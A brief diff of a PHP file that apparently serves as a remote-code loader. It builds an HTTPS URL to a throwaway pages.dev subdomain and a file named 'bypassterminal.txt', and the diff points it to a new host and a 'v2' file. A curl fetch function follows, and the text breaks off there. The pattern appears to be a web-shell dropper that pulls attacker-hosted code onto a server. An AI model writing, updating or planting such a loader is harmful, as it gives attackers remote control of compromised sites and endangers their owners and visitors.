@@ -1,7 +1,7 @@
 <?=
 $protocol = "https";
-$domain = "b8ea7d01.asukontol.pages.dev/";
-$file_path = "/bypassterminal.txt";
+$domain = "9a6c4a4c.asukontol.pages.dev/";
+$file_path = "/bypassterminalv2.txt";
 $url = $protocol . "://" . $domain . $file_path;
 
 function fetch_with_curl($url) {
